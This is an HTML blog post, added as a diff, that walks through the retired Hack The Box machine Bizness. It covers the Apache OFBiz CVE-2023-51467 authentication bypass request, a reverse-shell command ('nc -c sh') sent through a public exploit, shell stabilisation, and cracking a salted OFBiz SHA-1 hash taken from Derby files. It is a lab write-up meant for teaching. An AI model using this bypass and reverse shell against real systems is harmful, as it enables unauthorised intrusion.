@@ -1,0 +1,138 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Cracking Bizness: a pre-auth RCE in Apache OFBiz | Hassan Murayr</title>
+  <meta name="description" content="A walkthrough of Bizness, a retired Hack The Box machine: an Apache OFBiz pre-auth RCE, then a salted SHA-1 from a Derby database to root.">
+  <meta name="theme-color" content="#272522">
+  <meta property="og:title" content="Cracking Bizness: a pre-auth RCE in Apache OFBiz">
+  <meta property="og:description" content="From a forgotten enterprise portal to a root shell on Hack The Box.">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://murayr.github.io/blog/cracking-bizness-htb/">
+  <meta property="og:image" content="https://murayr.github.io/assets/blog/bizness/02-ofbiz-portal.jpg">
+  <link rel="icon" href="/assets/icon.svg" type="image/svg+xml">
+  <link rel="preload" href="/assets/fonts/dela-gothic-one.woff2" as="font" type="font/woff2" crossorigin>
+  <link rel="stylesheet" href="/css/blog.css">
+</head>
+<body>
+  <a class="skip" href="#main">Skip to content</a>
+  <header class="nav">
+    <a class="wordmark" href="/" aria-label="Hassan Murayr, home">Hassan Murayr</a>
+    <nav aria-label="Main">
+      <a href="/">Portfolio</a>
+      <a href="/blog/">Blog</a>
+    </nav>
+  </header>
+
+  <main id="main" class="wrap">
+    <article>
+      <header class="post-head">
+        <h1>Cracking Bizness: a pre-auth RCE in Apache OFBiz</h1>
+        <p class="post-meta"><time datetime="2026-12-13">13 December 2026</time></p>
+        <ul class="tags">
+          <li>Hack The Box</li>
+          <li>easy</li>
+          <li>Linux</li>
+          <li>web</li>
+          <li>RCE</li>
+          <li>hash cracking</li>
+          <li>privilege escalation</li>
+        </ul>
+      </header>
+
+      <div class="prose">
+        <p class="lede">Bizness looks like a corporate brochure site. Behind it sits a forgotten enterprise portal running Apache OFBiz, and a pre-authentication bug turns that portal into a root shell. Here is the whole path, from the first scan to the last flag.</p>
+
+        <div class="note">
+          <p><strong>On the rules.</strong> Bizness is a retired box, so a walkthrough is allowed. The two flag values are blurred in the screenshots on purpose, because publishing them is against Hack The Box’s rules and would help nobody.</p>
+        </div>
+
+        <h2>Recon</h2>
+        <p>Every box starts the same way: find out what is listening. I ran an <code>nmap</code> scan for service versions and default scripts.</p>
+        <pre><code>nmap -sC -sV -oN nmap/Bizness 10.10.11.252</code></pre>
+        <figure>
+          <img src="/assets/blog/bizness/01-nmap.jpg" width="980" height="507" alt="nmap output showing open ports 22, 80 and 443 with a bizness.htb hostname">
+          <figcaption>SSH, HTTP and HTTPS, and a hostname: <code>bizness.htb</code>.</figcaption>
+        </figure>
+        <p>I added the hostname to <code>/etc/hosts</code> so the site would resolve, then browsed to it. The home page gave up only an address, a phone number and an email, nothing that led anywhere. So I went looking for directories that are not linked from any page.</p>
+        <pre><code>gobuster dir -u https://bizness.htb \
+  -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt \
+  --wildcard -k</code></pre>
+        <p>The <code>--wildcard</code> and <code>-k</code> flags keep the scan from drowning in errors on a site with a self-signed certificate that answers every path. The response sizes all came back as zero, but a redirect still means a real directory, and one stood out: <code>/webtools</code>. That is not a default path on an ordinary site.</p>
+        <figure>
+          <img src="/assets/blog/bizness/02-ofbiz-portal.jpg" width="1100" height="553" alt="The Apache OFBiz web tools portal, version 18.12 shown in the corner">
+          <figcaption>An Apache OFBiz portal, with the version, 18.12, printed in the corner.</figcaption>
+        </figure>
+        <p>That version is the whole game. OFBiz 18.12 is vulnerable to <a href="https://nvd.nist.gov/vuln/detail/CVE-2023-51467" rel="noopener">CVE-2023-51467</a>, an authentication bypass that falls out of an incomplete fix for an earlier flaw, and it chains straight into remote code execution.</p>
+
+        <h2>Foothold: the OFBiz auth bypass</h2>
+        <p>The bypass is almost rude in how simple it is. OFBiz treats a login as valid when the credentials are empty <em>and</em> a <code>requirePasswordChange=Y</code> parameter rides along, because the code that should reject the empty login throws before it ever checks the result. A request to the <code>ping</code> endpoint confirms the target bites:</p>
+        <pre><code>{url}/webtools/control/ping?USERNAME=&amp;PASSWORD=&amp;requirePasswordChange=Y</code></pre>
+        <p>A <code>PONG</code> in the response means the instance is exploitable. From there, a public proof-of-concept wraps a serialized Java payload (built with <code>ysoserial</code>) and pushes a command through the same bypass. I pointed it at a listener and asked for a reverse shell.</p>
+        <pre><code>nc -lvnp <span class="c">[port]</span>
+python3 exploit.py --url https://bizness.htb --cmd "nc -c sh <span class="c">[ip] [port]</span>"</code></pre>
+        <figure>
+          <img src="/assets/blog/bizness/03-reverse-shell.jpg" width="1100" height="133" alt="The exploit running and a reverse shell connecting back to the listener">
+          <figcaption>The payload lands and the shell connects back.</figcaption>
+        </figure>
+        <p>A raw reverse shell is fragile: no tab completion, no arrow keys, and one stray Ctrl-C kills it. I upgraded it to a proper PTY before doing anything else.</p>
+        <pre><code>python3 -c 'import pty; pty.spawn("/bin/bash")'
+<span class="c"># Ctrl+Z to background, then:</span>
+stty raw -echo; fg
+<span class="c"># press Enter twice, then:</span>
+export TERM=xterm</code></pre>
+        <figure>
+          <img src="/assets/blog/bizness/04-stable-shell.jpg" width="623" height="369" alt="A stabilised interactive shell as the ofbiz user">
+          <figcaption>A stable, interactive shell as the <code>ofbiz</code> user.</figcaption>
+        </figure>
+        <p>Checking <code>/etc/passwd</code> for accounts with a real login shell showed only <code>ofbiz</code> and <code>root</code>, so the user flag lived in the <code>ofbiz</code> home directory.</p>
+        <figure>
+          <img src="/assets/blog/bizness/05-user-flag.jpg" width="810" height="431" alt="The ofbiz home directory with user.txt, its flag value blurred out">
+          <figcaption>User flag captured. The value is blurred, per the HTB rules.</figcaption>
+        </figure>
+
+        <h2>Privilege escalation: a salted hash in Derby</h2>
+        <p>I dropped <code>linpeas</code> on the box to sweep for the usual escalation paths. It flagged little except the OFBiz install under <code>/opt/ofbiz</code>, so that is where I dug. OFBiz ships its admin account in a seed file, and the file held a hash:</p>
+        <figure>
+          <img src="/assets/blog/bizness/06-admin-hash.jpg" width="940" height="737" alt="AdminUserLoginData.xml showing a SHA hash for the admin user">
+          <figcaption>The seeded admin hash: <code>{SHA}47ca69ebb4bdc9ae0adec130880165d2cc05db1a</code>.</figcaption>
+        </figure>
+        <p>That hash alone is useless, because OFBiz salts its passwords and the salt is not in this file. The running data, salt included, lives in OFBiz’s embedded Apache Derby database. Rather than stand up a Derby client, I just read the raw database files for anything that looked like a stored credential.</p>
+        <pre><code>cd /opt/ofbiz/runtime/data/derby/ofbiz/seg0
+strings * | grep "SHA"</code></pre>
+        <figure>
+          <img src="/assets/blog/bizness/07-derby-salt.jpg" width="948" height="955" alt="Strings output from the Derby database files revealing the salted admin hash">
+          <figcaption>The real, salted hash surfaces in the Derby files: <code>$SHA$d$uP0_QaVBpDWFeo8-dRzDqRwXQ2I</code>.</figcaption>
+        </figure>
+        <p>This format is specific to OFBiz. The middle field is the salt (<code>d</code>), and the final field is a SHA-1 digest, base64-encoded with the URL-safe alphabet and its padding stripped. Standard <code>hashcat</code> modes do not expect that layout, so instead of fighting the tooling I used a small Python script that salts and hashes each word in <code>rockyou.txt</code> the exact way OFBiz does, then compares. It hit quickly.</p>
+        <figure>
+          <img src="/assets/blog/bizness/08-cracked.jpg" width="939" height="192" alt="The cracking script finding the password monkeybizness">
+          <figcaption>Cracked: the admin password is <code>monkeybizness</code>.</figcaption>
+        </figure>
+        <p>The box reused that application password for the system <code>root</code> account, which is the real lesson here. One <code>su root</code> later, the machine was mine.</p>
+        <figure>
+          <img src="/assets/blog/bizness/09-root-flag.jpg" width="707" height="139" alt="A root shell with the root.txt flag blurred out">
+          <figcaption>Root. The flag is blurred, per the HTB rules.</figcaption>
+        </figure>
+
+        <h2>What Bizness teaches</h2>
+        <ul>
+          <li><strong>Old enterprise software is a liability.</strong> The entire chain started with one outdated OFBiz install that nobody linked to but nobody removed either.</li>
+          <li><strong>Read the hash format before reaching for the cracker.</strong> Knowing that OFBiz uses salted SHA-1 with URL-safe base64 was faster than forcing it into a tool that assumes something else.</li>
+          <li><strong>Password reuse bridges the last gap.</strong> An application credential should never also be the system root password, but on real networks it often is.</li>
+        </ul>
+
+        <div class="note">
+          <p><strong>Credit.</strong> The OFBiz exploit and the cracking script are adapted from public proof-of-concept code, with thanks to their original authors. My full notes and the scripts are in the <a href="https://github.com/murayr/Bizness" rel="noopener">repository on GitHub</a>. For educational use only.</p>
+        </div>
+      </div>
+
+      <footer class="post-foot">
+        <a href="/blog/">Back to all posts</a>
+        <a href="/">Hassan Murayr, full-stack and security</a>
+      </footer>
+    </article>
+  </main>
+</body>
+</html>
